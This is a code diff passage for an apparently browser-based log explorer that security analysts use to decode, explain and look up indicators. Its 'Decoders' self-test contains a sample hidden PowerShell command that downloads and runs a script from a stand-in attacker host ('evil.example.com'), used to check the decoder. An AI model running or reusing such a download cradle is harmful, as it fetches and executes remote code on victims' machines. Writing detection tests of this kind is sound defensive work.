+        var d = new Date(t), loc = d.getFullYear() + '-' + pad2(d.getMonth() + 1) + '-' + pad2(d.getDate()) + ' ' + pad2(d.getHours()) + ':' + pad2(d.getMinutes()) + ':' + pad2(d.getSeconds());
+        T('Time zone: local time follows this computer', fmtTime(t) === loc && tzLabel() === 'local time', fmtTime(t));
+        T('Time zone: parsing is unchanged (still stored as UTC)', parseTime('2026-01-01T05:00:00Z') === t);
+      } finally { setTimeZone('utc'); }
+    });
+
+    safe('Decoders', function () {
+      function u16b64(s) { var b = ''; for (var i = 0; i < s.length; i++) { var c = s.charCodeAt(i); b += String.fromCharCode(c & 255, c >> 8); } return btoa(b); }
+      var script = 'IEX (New-Object Net.WebClient).DownloadString("http://evil.example.com/a.ps1")';
+      var cmd = 'powershell.exe -NoP -W Hidden -enc ' + u16b64(script);
+      var d1 = decode('ps', cmd);
+      T('Decode: PowerShell -enc argument (UTF-16LE Base64)', d1.text === script, d1.text);
+      T('Decode: -EncodedCommand and -e prefixes also found', decode('ps', 'pwsh -EncodedCommand ' + u16b64('whoami')).text === 'whoami' && decode('ps', 'powershell -e ' + u16b64('Get-Process')).text === 'Get-Process');
+      T('Suggest: PowerShell decoder first for an encoded command', suggestDecoders(cmd)[0] === 'ps', suggestDecoders(cmd).join(','));
+      T('Decode: Base64 (whole value and the longest run inside text)', decode('b64', 'aGVsbG8gd29ybGQ=').text === 'hello world' && decode('b64', 'x=[Convert]::FromBase64String("aGVsbG8gd29ybGQgZnJvbSBiYXNlNjQ=")').text === 'hello world from base64');
+      T('Decode: URL-safe Base64 without padding', decode('b64', 'PDw_Pz4-').text === '<<??>>', decode('b64', 'PDw_Pz4-').text);
+      var gz = decode('b64', 'H4sIAAAAAAAAA8tIzcnJBwCGphA2BQAAAA==');
+      T('Decode: gzip data is recognized and the next step suggested', gz.magic === 'gzip' && /gzip/.test(gz.note) && suggestDecoders('H4sIAAAAAAAAA8tIzcnJBwCGphA2BQAAAA==')[0] === 'gzip', gz.note);
+      T('Decode: URL %xx', decode('url', 'a%20b%2Fc%3Fd%3D%E2%9C%93').text === 'a b/c?d=\u2713', decode('url', 'a%20b%2Fc%3Fd%3D%E2%9C%93').text);
+      T('Decode: hex and \\x escapes', decode('hex', '68656c6c6f').text === 'hello' && decode('hex', '\\x68\\x69\\x21\\x21').text === 'hi!!');
+      T('Decode: HTML entities', decode('html', '&lt;script&gt;alert(&#39;x&#x27;)&lt;/script&gt;').text === "<script>alert('x')<\/script>");
+      T('Decode: backslash escapes', decode('unescape', 'a\\nb\\u0041\\x42').text === 'a\nbAB');
+      var err = ''; try { decode('b64', 'hello'); } catch (e) { err = e.message; }
+      T('Decode: a clear message when there is nothing to decode', err === 'No Base64 text found', err);
+      T('Suggest: nothing for plain words, numbers or hashes', suggestDecoders('administrator').length === 0 && suggestDecoders('4625').length === 0 && suggestDecoders('44d88612fea8a8f36de82e1278abb02f').length === 0, suggestDecoders('44d88612fea8a8f36de82e1278abb02f').join(','));
+    });
+
+    safe('Code explanations', function () {
+      function has(n, v, re) { return explain(n, v).some(function (x) { return re.test(x); }); }
+      T('Explain: Windows event IDs by field name (EventCode 4625, event.code 4688)', has('EventCode', '4625', /failed to log on/) && has('event.code', '4688', /new process/));
+      T('Explain: Sysmon IDs are labelled as Sysmon', has('winlog.event_id', '1', /^Sysmon 1: Process creation/) && has('EventID', '10', /lsass/));
+      T('Explain: logon types', has('LogonType', '10', /RDP/) && has('winlog.event_data.LogonType', '3', /Network/));
+      T('Explain: NTSTATUS codes in any field, any case', has('SubStatus', '0xC000006A', /Wrong password/) && has('x', '0xc0000234', /locked out/));
+      T('Explain: logon failure reason %%2313', has('FailureReason', '%%2313', /bad password/));
+      T('Explain: Kerberos encryption type, decimal too (0x17 / 23 = RC4)', has('TicketEncryptionType', '0x17', /RC4/) && has('etype', '23', /RC4/) && has('TicketEncryptionType', '0x12', /AES256/));
+      T('Explain: Kerberos ticket options decoded to flags', explain('TicketOptions', '0x40810010')[0] === 'Ticket options: Forwardable, Renewable, Canonicalize, Renewable-ok', explain('TicketOptions', '0x40810010')[0]);
+      T('Explain: Kerberos result code in a status field', has('Status', '0x18', /wrong password/) && has('FailureCode', '0x12', /disabled/));
+      T('Explain: ports and HTTP status', has('dest_port', '3389', /RDP/) && has('destination.port', '445', /SMB/) && has('http.response.status_code', '404', /Not Found/) && has('sc_status', '503', /Unavailable/));
+      T('Explain: well-known SIDs and domain RIDs', has('user_sid', 'S-1-5-18', /Local System/) && has('sid', 'S-1-5-21-1111-2222-3333-512', /Domain Admins/) && has('sid', 'S-1-16-12288', /High integrity/));
+      T('Explain: nothing without context (4625 in a message field, 443 in a count)', explain('message', '4625').length === 0 && explain('count', '443').length === 0);
+    });
+
+    safe('More IOC types', function () {
+      var txt = 'Exploit CVE-2021-44228 via T1059.001 (TA0002) by S-1-5-21-1111-2222-3333-500 set HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Shell and ran C:\\Program Files\\Google Chrome\\chrome.exe, then \\\\files.example.com\\share\\x.ps1.';
+      var got = extractIocs(txt).map(function (o) { return o.type + ':' + o.value; });
+      function has(x) { return got.indexOf(x) !== -1; }
+      T('IOC: CVE, ATT&CK technique and tactic IDs', has('cve:CVE-2021-44228') && has('mitre:T1059.001') && has('mitre:TA0002'), got.join(' | '));
+      T('IOC: SID', has('sid:S-1-5-21-1111-2222-3333-500'), got.join(' | '));
+      T('IOC: registry key with spaces in its path', has('regkey:HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Shell'), got.join(' | '));
+      T('IOC: Windows file path with spaces, trailing comma dropped', has('path:C:\\Program Files\\Google Chrome\\chrome.exe'), got.join(' | '));
+      T('IOC: UNC path and its server name', has('path:\\\\files.example.com\\share\\x.ps1') && has('domain:files.example.com'), got.join(' | '));
+      var none = extractIocs('T1 T12345 build T9999 CVE-21-1 S-1 C: ok').map(function (o) { return o.type + ':' + o.value; });
+      T('IOC: no false hits on T1, T12345, short CVE or a bare drive letter', none.length === 0, none.join(' | '));
+      var js = extractIocs('{"path":"C:\\\\Users\\\\bob\\\\a.exe","key":"HKCU\\\\Software\\\\Run"}').map(function (o) { return o.type + ':' + o.value; });
+      T('IOC: paths and registry keys inside JSON text (doubled backslashes)', js.indexOf('path:C:\\Users\\bob\\a.exe') !== -1 && js.indexOf('regkey:HKCU\\Software\\Run') !== -1, js.join(' | '));
+      T('IOC: classify whole values of the new kinds', classify('cve-2024-3094').type === 'cve' && classify('T1003').type === 'mitre' && classify('\\REGISTRY\\MACHINE\\SYSTEM\\CurrentControlSet\\Services\\evil').type === 'regkey');
+    });
+
+    safe('Lookup links', function () {
+      try {
+        var h = lookupList(classify('44d88612fea8a8f36de82e1278abb02f'))[0];
+        T('Lookup: hashes open VirusTotal file reports', h && h.url === 'https://www.virustotal.com/gui/file/44d88612fea8a8f36de82e1278abb02f', h && h.url);
+        T('Lookup: CVE opens NVD, technique opens MITRE ATT&CK', lookupList(classify('CVE-2021-44228'))[0].url === 'https://nvd.nist.gov/vuln/detail/CVE-2021-44228' && lookupList(classify('T1059.001'))[0].url === 'https://attack.mitre.org/techniques/T1059/001/' && lookupList(classify('TA0002'))[0].url === 'https://attack.mitre.org/tactics/TA0002/');
+        var n = setLookups([
+          { name: 'Shodan', url: 'https://www.shodan.io/host/{value}', types: ['ip'] },
+          { name: 'CMDB', url: 'https://cmdb.example/ip?q={value}', types: ['ip'], all: true },
+          { name: 'Directory', url: 'https://idp.example/search?q={value}', types: ['any'] },
+          { name: 'Bad', url: 'javascript:alert({value})', types: ['ip'] },
+          { name: 'No placeholder', url: 'https://x.example/', types: ['ip'] }
+        ]);
+        T('Lookup: your own links are validated (https/http, {value} required)', n === 3, String(n));
+        var pub = lookupList(classify('8.8.8.8'), '8.8.8.8').map(function (x) { return x.site; });
+        var prv = lookupList(classify('10.0.0.5'), '10.0.0.5').map(function (x) { return x.site; });
+        T('Lookup: public IP gets built-in and your links; private IP only links marked "also private"', pub.join(',') === 'AbuseIPDB,Shodan,CMDB,Directory' && prv.join(',') === 'CMDB,Directory', pub.join(',') + ' / ' + prv.join(','));
+        var dir = lookupList(null, 'jdoe & co')[0];
+        T('Lookup: values are URL-encoded into the template', dir && dir.url === 'https://idp.example/search?q=jdoe%20%26%20co', dir && dir.url);
+        T('Lookup: lookupFor still gives the first link', lookupFor('8.8.8.8').site === 'AbuseIPDB');
+      } finally { setLookups([]); }
+    });
+
+    safe('Subnets and rare values', function () {
+      T('Subnet keys for IPv4 /24 /16 /8', subnetKey('203.0.113.77', 24) === '203.0.113.0/24' && subnetKey('203.0.113.77', 16) === '203.0.0.0/16' && subnetKey('203.0.113.77', 8) === '203.0.0.0/8');
+      T('Subnet keys for IPv6 (/64 for the /24 setting) and non-IPs', subnetKey('2001:db8:1:2:3::1', 24) === '2001:db8:1:2::/64' && subnetKey('2001:db8::1', 16) === '2001:db8:0::/48' && subnetKey('host-1', 24) === null, subnetKey('2001:db8::1', 16));
+      var m = analyze('ip,user\n10.1.2.3,a\n10.1.2.4,a\n10.1.9.9,b\n10.1.2.3,c\nhost-1,d\n');
+      var g = listEntries(m, field(m, 'ip'), { mode: 'dedup', subnet: 24 }).items.map(function (x) { return x.v + ' ' + x.n + ' rows ' + x.k + ' IPs'; });
+      T('Dedup grouped by /24: rows and distinct IPs per subnet; non-IPs kept', eq(g, ['10.1.2.0/24 3 rows 2 IPs', '10.1.9.0/24 1 rows 1 IPs', 'host-1 1 rows 1 IPs']), g.join(' | '));
+      var it = listEntries(m, field(m, 'ip'), { mode: 'dedup', subnet: 24 }).items[0];
+      T('Subnet row carries its member IPs (for filtering)', eq(it.vals.slice().sort(), ['10.1.2.3', '10.1.2.4']), JSON.stringify(it.vals));
+      var rare = listEntries(m, field(m, 'user'), { mode: 'dedup', maxRows: 1 }).items.map(function (x) { return x.v; });
+      T('Rare values: only values in at most N rows', eq(rare.sort(), ['b', 'c', 'd']), rare.join(','));
+      var rp = listEntries(m, field(m, 'user'), { mode: 'pivot', pivotFields: ['ip'], maxRows: 1 }).items.length;
+      T('Rare values also apply to pivot combinations', rp === 5, String(rp));
+    });
+
+    safe('Grid and highlight rules', function () {
+      var m = analyze('time,user,ip\n2026-01-01T00:00:02Z,alice,1.1.1.1\n2026-01-01T00:00:01Z,Bob,2.2.2.2\n2026-01-01T00:00:03Z,carol,\n');
+      var g = gridEntries(m, ['user', 'ip'], {});
+      T('Grid: one item per row with the chosen columns (empty = null)', g.items.length === 3 && eq(g.items[2].cells, ['carol', null]) && g.items[0].v === 'alice\t1.1.1.1', JSON.stringify(g.items[2].cells));
+      T('Grid: sort by time and by a column', gridEntries(m, ['user'], { sortKey: 'time' }).items[0].cells[0] === 'Bob' && gridEntries(m, ['user'], { sortKey: 'g0', sortDir: -1 }).items[0].cells[0] === 'carol');
+      T('Grid: search across columns, and the filter mask applies', gridEntries(m, ['user', 'ip'], { search: '2.2' }).items.length === 1 && gridEntries(m, ['user'], { mask: buildMask(m, [{ field: 'user', values: ['alice'] }]) }).items.length === 1);
+      var j = analyzeJson('[{"tags":["a","b","a"]},{"tags":["c"]}]');
+      T('Grid: array values in one row are joined with |', gridEntries(j, ['tags'], {}).items[0].cells[0] === 'a | b', gridEntries(j, ['tags'], {}).items[0].cells[0]);
+      var hl = rowHighlights(m, [{ field: 'user', op: 'eq', value: 'bob', color: 'red' }, { field: 'ip', op: 'starts', value: '1.', color: 'green' }, { field: 'user', op: 'regex', value: '(', color: 'blue' }]);
+      T('Highlight: rule per row, first match wins, case-insensitive, bad regex ignored', eq(Array.from(hl), [2, 1, 0]), JSON.stringify(Array.from(hl)));
+      T('Highlight: rules that are switched off are skipped', eq(Array.from(rowHighlights(m, [{ field: 'user', op: 'contains', value: 'o', on: false }])), [0, 0, 0]));
+      T('Highlight: value test for dedup and pivot lists', valueHighlight([{ field: 'user', op: 'contains', value: 'AR' }], 'user', 'carol') === 1 && valueHighlight([{ field: 'user', op: 'contains', value: 'AR' }], 'ip', 'carol') === 0);
+    });
+
     safe('Pivot field picker filter', function () {
       var names = analyzeJson(KIBANA).fields.map(function (f) { return f.name; });
       var a = names.filter(function (n) { return nameMatches(n, 'src ip'); });
@@ -2479,7 +3090,10 @@ THE SOFTWARE.
     analyzeJson: analyzeJson, jsonRecords: jsonRecords, analyzeRecords: analyzeRecords, hideMatch: hideMatch, isHidden: isHidden, nameMatches: nameMatches, hidePrefixes: hidePrefixes,
     buildMask: buildMask, maskCount: maskCount, listEntries: listEntries, valueDetails: valueDetails, pivot: pivot,
     toCSV: toCSV, exportRowsCSV: exportRowsCSV, looksJson: looksJson, tryParse: tryParse, FAIL: FAIL,
-    parseTime: parseTime, fmtTime: fmtTime, setTimeColumn: setTimeColumn,
+    parseTime: parseTime, fmtTime: fmtTime, setTimeColumn: setTimeColumn, setTimeZone: setTimeZone, tzLabel: tzLabel, localOffsetLabel: localOffsetLabel, offLabel: offLabel,
+    decode: decode, DECODERS: DECODERS, suggestDecoders: suggestDecoders, gzipInput: gzipInput, bytesText: bytesText, magic: magic, MAGIC_NOTE: MAGIC_NOTE, explain: explain,
+    lookupList: lookupList, setLookups: setLookups, validLookup: validLookup, LK_TYPES: LK_TYPES, subnetKey: subnetKey, gridEntries: gridEntries, rowValues: rowValues,
+    rowHighlights: rowHighlights, valueHighlight: valueHighlight, hlTest: hlTest, HL_COLORS: HL_COLORS,
     extractIocs: extractIocs, extractAll: extractAll, classify: classify, lookupUrl: lookupUrl, lookupFor: lookupFor,
     defang: defang, IOC_LABEL: IOC_LABEL, toQuery: toQuery,
     buildRegex: buildRegex, groupName: groupName, selfTest: selfTest,
@@ -2509,6 +3123,8 @@ THE SOFTWARE.
   };
 
   var S = {
+    gridCols: (function () { try { var g = JSON.parse(localStorage.getItem('cfe.gridcols') || '[]'); return Array.isArray(g) ? g.filter(function (x) { return typeof x === 'string'; }) : []; } catch (e) { return []; } })(),
+    rare: { on: false, n: Math.max(1, parseInt(localStorage.getItem('cfe.raren') || '2', 10) || 2) }, subnet: 0, dec: null,
     hide: (function () { try { var h = JSON.parse(localStorage.getItem('cfe.hide') || '[]'); return Array.isArray(h) ? h.filter(function (x) { return typeof x === 'string'; }) : []; } catch (e) { return []; } })(), showHidden: false,
     model: null, fileName: '', encoding: '', field: null, mode: 'all', pivotFields: [], search: '', regex: false,
     sortKey: null, sortDir: null, filters: [], mask: null, maskN: 0, view: [], viewErr: null,
@@ -2715,7 +3331,8 @@ THE SOFTWARE.
   function setModel(name, m, encoding) {
     S.model = m; S.fileName = name; S.encoding = encoding;
     S.filters = []; S.mask = null; S.maskN = 0; S.statsCache = new Map(); S.checked = new Set();
-    S.field = null; S.search = ''; $('valSearch').value = ''; S.pivotFields = [];
+    S.field = null; S.search = ''; $('valSearch').value = ''; S.pivotFields = []; S.dec = null;
+    recomputeHighlights();
     var info = $('fileInfo'); info.textContent = '';
     info.appendChild(el('b', '', name));
     var bits = [plural(m.rowCount, 'row'), plural(m.columns.length, 'column'), plural(m.fields.length, 'field')];
@@ -2735,7 +3352,7 @@ THE SOFTWARE.
     var none = el('option', '', '(none)'); none.value = ''; ts.appendChild(none);
     m.columns.forEach(function (c) { var o = el('option', '', c); o.value = c; ts.appendChild(o); });
     ts.value = m.timeCol || '';
-    $('timeWrap').hidden = false; $('btnIocs').hidden = false;
+    $('timeWrap').hidden = false; $('tzWrap').hidden = false; $('btnIocs').hidden = false;
     $('empty').hidden = true; $('viewer').hidden = false;
     renderFilterBar();
     renderFieldList();
@@ -2747,6 +3364,25 @@ THE SOFTWARE.
     var n = C.setTimeColumn(S.model, this.value || null);
     if (this.value) toast(fmt(n) + ' of ' + fmt(S.model.rowCount) + ' rows have a readable time in ' + this.value, n === 0);
     if (S.filters.some(function (f) { return f.time; })) applyFilters(); else { renderFieldList(); renderViewer(); }
+  });
+
+  // ---------- display time zone
+  (function () {
+    var sel = $('tzSel'), offs = [];
+    for (var h = -12; h <= 14; h++) if (h) offs.push(h * 60);
+    [-210, 210, 270, 330, 345, 390, 570, 630].forEach(function (x) { offs.push(x); });
+    offs.sort(function (a, b) { return a - b; });
+    function opt(v, t) { var o = el('option', '', t); o.value = v; sel.appendChild(o); }
+    opt('utc', 'UTC'); opt('local', 'Local time (' + C.localOffsetLabel() + ' now)');
+    offs.forEach(function (m) { var l = C.offLabel(m); opt(l.slice(3), l); });
+    var saved = load('tz') || 'utc';
+    if (!Array.prototype.some.call(sel.options, function (o) { return o.value === saved; })) saved = 'utc';
+    sel.value = saved; C.setTimeZone(saved);
+  })();
+  $('tzSel').addEventListener('change', function () {
+    C.setTimeZone(this.value); store('tz', this.value);
+    if (S.model) { renderFilterBar(); renderViewer(); }
+    toast('Times are now shown in ' + C.tzLabel());
   });
 
   function fieldStats(f) {
@@ -2974,16 +3610,176 @@ THE SOFTWARE.
     var pk = e.target.closest('[data-pick],#pivotAdd');
     if (pk) { e.stopPropagation(); openPivotPicker(pk); }
   });
+  // ---------- grid columns
+  var MAX_GRID = 30;
+  function defaultGridCols() {
+    var m = S.model, f = S.field, out = f ? [f.name] : [];
+    var good = m.fields.filter(function (x) {
+      return x !== f && x.kind !== 'raw' && !(x.kind === 'column' && x.json) && x.name !== m.timeCol && !C.isHidden(x.name, S.hide) && C.stats(x, null).filled >= m.rowCount * 0.5;
+    });
+    for (var i = 0; i < good.length && out.length < 6; i++) out.push(good[i].name);
+    return out;
+  }
+  function renderGridControls() {
+    var wrap = $('gridWrap'), m = S.model; wrap.textContent = '';
+    S.gridCols = S.gridCols.filter(function (n, i, a) { return m.byName.has(n) && a.indexOf(n) === i; }).slice(0, MAX_GRID);
+    if (!S.gridCols.length) S.gridCols = defaultGridCols();
+    wrap.appendChild(document.createTextNode('columns'));
+    S.gridCols.forEach(function (name, j) {
+      var box = el('span', 'pf'), b = el('button', 'pfb', name); b.type = 'button'; b.dataset.gpick = j;
+      b.title = name + '\nColumn ' + (j + 1) + '. Click to choose columns (filterable, several at once)';
+      box.appendChild(b);
+      if (S.gridCols.length > 1) { var rm = el('button', 'rm', '×'); rm.type = 'button'; rm.dataset.grm = j; rm.title = 'Remove this column'; box.appendChild(rm); }
+      wrap.appendChild(box);
+    });
+    var add = el('button', 'btn small', '+ columns'); add.type = 'button'; add.id = 'gridAdd';
+    add.title = 'Choose the grid columns: filter the list, tick up to ' + MAX_GRID + ', apply';
+    wrap.appendChild(add);
+  }
+  function gridChanged() { store('gridcols', JSON.stringify(S.gridCols)); S.sortKey = null; S.sortDir = null; $('vbody').scrollTop = 0; renderViewer(); }
+  $('gridWrap').addEventListener('click', function (e) {
+    var rm = e.target.closest('[data-grm]');
+    if (rm) { S.gridCols.splice(+rm.dataset.grm, 1); gridChanged(); return; }
+    var pk = e.target.closest('[data-gpick],#gridAdd');
+    if (pk) {
+      e.stopPropagation();
+      openFieldPicker({ anchor: pk, title: 'Grid columns', selected: S.gridCols, exclude: null, max: MAX_GRID, what: 'column',
+        onApply: function (sel) { var changed = sel.join('\n') !== S.gridCols.join('\n'); S.gridCols = sel; if (changed) gridChanged(); var b = $('gridAdd'); if (b) b.focus(); } });
+    }
+  });
+  function gridHeader() { return ['Row'].concat(hasTime() ? ['Time (' + C.tzLabel() + ')'] : [], S.gridCols); }
+
+  // ---------- rare values and IP subnets
+  function subnetActive() { return S.mode === 'dedup' && S.subnet > 0 && !!S.field && S.field.ioc === 'IP'; }
+  $('rareOn').addEventListener('change', function () {
+    S.rare.on = this.checked;
+    if (S.rare.on) { S.sortKey = S.mode === 'dedup' ? 'rows' : 'count'; S.sortDir = 1; }
+    else { S.sortKey = null; S.sortDir = null; }
+    $('vbody').scrollTop = 0; renderViewer();
+  });
+  var rareTimer;
+  $('rareN').addEventListener('input', function () {
+    var n = parseInt(this.value, 10);
+    if (!(n >= 1)) return;
+    S.rare.n = n; store('raren', String(n));
+    clearTimeout(rareTimer);
+    if (S.rare.on) rareTimer = setTimeout(function () { $('vbody').scrollTop = 0; renderViewer(); }, 200);
+  });
+  $('subnetSel').addEventListener('change', function () {
+    S.subnet = +this.value; S.checked = new Set(); S.sortKey = null; S.sortDir = null; $('vbody').scrollTop = 0; renderViewer();
+  });
+  // Ticked values, with subnet groups expanded to their member IPs.
+  function expandValues(values) {
+    if (!subnetActive()) return values;
+    var byV = new Map(); S.view.forEach(function (it) { byV.set(it.v, it); });
+    var out = [];
+    values.forEach(function (v) { var it = byV.get(v); (it && it.vals ? it.vals : [v]).forEach(function (x) { if (out.indexOf(x) === -1) out.push(x); }); });
+    return out;
+  }
+
+  // ---------- highlight rules
+  S.hl = (function () { try { var h = JSON.parse(load('hl') || '[]'); return Array.isArray(h) ? h.filter(function (r) { return r && typeof r.field === 'string' && typeof r.value === 'string'; }) : []; } catch (e) { return []; } })();
+  S.hlRows = null;
+  function recomputeHighlights() { S.hlRows = S.model && S.hl.length ? C.rowHighlights(S.model, S.hl) : null; }
+  function rowHl(it) {
+    if (!S.hl.length) return 0;
+    if (S.mode === 'all' || S.mode === 'grid') return S.hlRows ? S.hlRows[it.r - 1] : 0;
+    if (it.vals) return 0;
+    var k = C.valueHighlight(S.hl, S.field.name, it.v);
+    if (!k && S.mode === 'pivot') for (var j = 0; j < it.bs.length && !k; j++) if (it.bs[j] !== null) k = C.valueHighlight(S.hl, S.pivotFields[j], it.bs[j]);
+    return k;
+  }
+  function saveHighlights() { store('hl', JSON.stringify(S.hl)); recomputeHighlights(); if (S.field) { renderSummary(); renderRows(); } }
+  var HL_OPS = [['eq', 'is'], ['contains', 'contains'], ['starts', 'starts with'], ['regex', 'matches regex']];
+  function openHighlightManager(prefill) {
+    var wrap = el('div', 'hlm');
+    var fIn = el('input'), op = el('select'), val = el('input'), color = 'red', msg = el('span', 'hint');
+    fIn.type = 'text'; fIn.placeholder = 'Field name'; fIn.spellcheck = false; fIn.setAttribute('list', 'hlFields');
+    val.type = 'text'; val.placeholder = 'Value'; val.spellcheck = false;
+    HL_OPS.forEach(function (o) { var x = el('option', '', o[1]); x.value = o[0]; op.appendChild(x); });
+    var dl = el('datalist'); dl.id = 'hlFields';
+    if (S.model) S.model.fields.forEach(function (x) { var o = el('option'); o.value = x.name; dl.appendChild(o); });
+    if (prefill) { fIn.value = prefill.field; val.value = prefill.value; }
+    var sw = el('span', 'hl-sw');
+    function drawSw() {
+      sw.textContent = '';
+      C.HL_COLORS.forEach(function (c) {
+        var b = el('button', 'sw hlc-' + c + (c === color ? ' on' : '')); b.type = 'button'; b.title = c; b.setAttribute('aria-label', c);
+        b.addEventListener('click', function () { color = c; drawSw(); });
+        sw.appendChild(b);
+      });
+    }
+    function draw() {
+      wrap.textContent = '';
+      wrap.appendChild(el('p', 'muted', 'Rows whose field matches a rule get that color in All values and Grid. In Dedup and Pivot, matching values are colored. The first matching rule wins (use ↑ to reorder). Matching ignores case. Rules are kept in this browser and apply to every file with that field name.'));
+      var list = el('div', 'hl-list');
+      if (!S.hl.length) list.appendChild(el('div', 'muted', 'No highlight rules yet.'));
+      var counts = S.hlRows ? (function () { var c = {}; for (var i = 0; i < S.hlRows.length; i++) if (S.hlRows[i]) c[S.hlRows[i]] = (c[S.hlRows[i]] || 0) + 1; return c; })() : {};
+      S.hl.forEach(function (r, i) {
+        var row = el('div', 'hl-row');
+        var on = el('input'); on.type = 'checkbox'; on.checked = r.on !== false; on.title = 'Switch this rule on or off';
+        on.addEventListener('change', function () { r.on = this.checked; saveHighlights(); draw(); });
+        row.appendChild(on);
+        row.appendChild(el('span', 'sw hlc-' + (C.HL_COLORS.indexOf(r.color) !== -1 ? r.color : 'red')));
+        var txt = el('span', 'hl-txt'); txt.appendChild(el('code', '', r.field)); txt.appendChild(document.createTextNode(' ' + (HL_OPS.filter(function (o) { return o[0] === r.op; })[0] || HL_OPS[0])[1] + ' '));
+        txt.appendChild(el('code', '', r.value)); row.appendChild(txt);
+        var bad = r.op === 'regex' && !C.hlTest(r);
+        row.appendChild(el('span', bad ? 'err' : 'muted', bad ? 'invalid regex' : S.model ? (S.model.byName.has(r.field) ? plural(counts[i + 1] || 0, 'row') + ' in this file' : 'field not in this file') : ''));
+        var up = el('button', 'btn small', '↑'); up.type = 'button'; up.title = 'Move up (earlier rules win)'; up.disabled = i === 0;
+        up.addEventListener('click', function () { var x = S.hl.splice(i, 1)[0]; S.hl.splice(i - 1, 0, x); saveHighlights(); draw(); });
+        var del = el('button', 'btn small', 'Delete'); del.type = 'button';
+        del.addEventListener('click', function () { S.hl.splice(i, 1); saveHighlights(); draw(); });
+        row.appendChild(up); row.appendChild(del); list.appendChild(row);
+      });
+      wrap.appendChild(list);
+      var form = el('div', 'hl-form');
+      form.appendChild(fIn); form.appendChild(op); form.appendChild(val); form.appendChild(sw); drawSw();
+      var add = el('button', 'btn primary small', 'Add rule'); add.type = 'button';
+      add.addEventListener('click', function () {
+        var r = { field: fIn.value.trim(), op: op.value, value: val.value, color: color, on: true };
+        if (!r.field) { msg.textContent = 'Pick a field.'; return; }
+        if (r.value === '') { msg.textContent = 'Type a value.'; return; }
+        if (r.op === 'regex' && !C.hlTest(r)) { msg.textContent = 'That regex is not valid.'; return; }
+        S.hl.push(r); saveHighlights(); val.value = ''; msg.textContent = ''; draw(); toast('Added highlight rule for ' + r.field);
+      });
+      form.appendChild(add); form.appendChild(msg);
+      wrap.appendChild(form);
+      wrap.appendChild(dl);
+      if (S.hl.length) {
+        var clr = el('button', 'btn small', 'Delete all rules'); clr.type = 'button'; clr.style.marginTop = '10px';
+        clr.addEventListener('click', function () { S.hl = []; saveHighlights(); draw(); });
+        wrap.appendChild(clr);
+      }
+    }
+    draw();
+    openModal('Highlight rules', wrap);
+    setTimeout(function () { (prefill ? val : fIn).focus(); }, 0);
+  }
+
+  // ---------- grid horizontal scroll: keep the header and sticky columns in step
+  function syncGridScroll() {
+    var x = S.mode === 'grid' ? $('vbody').scrollLeft : 0;
+    $('thead').style.transform = x ? 'translateX(' + (-x) + 'px)' : '';
+    Array.prototype.forEach.call($('thead').querySelectorAll('.stk'), function (h) { h.style.transform = x ? 'translateX(' + x + 'px)' : ''; });
+  }
+  $('vbody').addEventListener('scroll', syncGridScroll);
+
   // ---------- pivot field picker: filter + tick several fields, then Apply
   var PV = null;
   function hidePivotPicker() { $('pvMenu').hidden = true; PV = null; }
   function openPivotPicker(anchor) {
-    if (!S.field || !S.model) return;
-    hideQueryMenu(); hideTimeMenu(); hideHideMenu();
-    var m = S.model, f = S.field;
-    PV = { sel: S.pivotFields.slice(), q: '', act: 0, items: [], anchor: anchor };
+    if (!S.field) return;
+    openFieldPicker({ anchor: anchor, title: 'Pivot ' + S.field.name + ' with…', selected: S.pivotFields, exclude: S.field, max: MAX_PIVOT, what: 'pivot field',
+      onApply: function (sel) { var changed = sel.join('\n') !== S.pivotFields.join('\n'); S.pivotFields = sel; if (changed) pivotChanged(); var b = $('pivotAdd'); if (b) b.focus(); } });
+  }
+  function openFieldPicker(opts) {
+    var anchor = opts.anchor;
+    if (!S.model) return;
+    hideQueryMenu(); hideTimeMenu(); hideHideMenu(); hideDecodeMenu();
+    var m = S.model, f = opts.exclude || null, MAXF = opts.max;
+    PV = { sel: opts.selected.slice(), q: '', act: 0, items: [], anchor: anchor };
     var menu = $('pvMenu'); menu.textContent = '';
-    menu.appendChild(el('div', 'qt', 'Pivot ' + f.name + ' with…'));
+    menu.appendChild(el('div', 'qt', opts.title));
     var top = el('div', 'pv-top'), inp = el('input'); inp.type = 'search'; inp.placeholder = 'Filter fields (several words: all must match)'; inp.spellcheck = false; inp.autocomplete = 'off';
     top.appendChild(inp); menu.appendChild(top);
     var chips = el('div', 'pv-sel'); menu.appendChild(chips);
@@ -2993,7 +3789,7 @@ THE SOFTWARE.
     var cancel = el('button', 'btn small', 'Cancel'); cancel.type = 'button';
     var apply = el('button', 'btn primary small', 'Apply'); apply.type = 'button';
     foot.appendChild(info); foot.appendChild(clr); foot.appendChild(cancel); foot.appendChild(apply); menu.appendChild(foot);
-    var all = m.fields.filter(function (x) { return x !== f && (PV.sel.indexOf(x.name) !== -1 || !C.isHidden(x.name, S.hide)); });
+    var all = m.fields.filter(function (x) { return (!f || x !== f) && (PV.sel.indexOf(x.name) !== -1 || !C.isHidden(x.name, S.hide)); });
     var filled = {}; all.forEach(function (x) { filled[x.name] = C.stats(x, null).filled; });
     function drawChips() {
       chips.textContent = '';
@@ -3004,7 +3800,7 @@ THE SOFTWARE.
         x.addEventListener('click', function (e) { e.stopPropagation(); toggle(n); });
         c.appendChild(x); chips.appendChild(c);
       });
-      info.textContent = PV.sel.length + ' of ' + MAX_PIVOT + ' ticked' + (PV.sel.length >= MAX_PIVOT ? ' (limit)' : '');
+      info.textContent = PV.sel.length + ' of ' + MAXF + ' ticked' + (PV.sel.length >= MAXF ? ' (limit)' : '');
       apply.disabled = !PV.sel.length;
     }
     function drawList() {
@@ -3012,7 +3808,7 @@ THE SOFTWARE.
       PV.items = all.filter(function (x) { return C.nameMatches(x.name, PV.q); });
       if (PV.act >= PV.items.length) PV.act = Math.max(0, PV.items.length - 1);
       if (!PV.items.length) list.appendChild(el('div', 'muted', '  No field matches.'));
-      var full = PV.sel.length >= MAX_PIVOT, frag = document.createDocumentFragment();
+      var full = PV.sel.length >= MAXF, frag = document.createDocumentFragment();
       PV.items.forEach(function (x, i) {
         var on = PV.sel.indexOf(x.name) !== -1, dis = !on && full;
         var it = el('div', 'pv-it' + (i === PV.act ? ' act' : '') + (dis ? ' dis' : '')); it.dataset.i = i;
@@ -3020,7 +3816,7 @@ THE SOFTWARE.
         var cb = el('input'); cb.type = 'checkbox'; cb.checked = on; cb.disabled = dis; cb.tabIndex = -1;
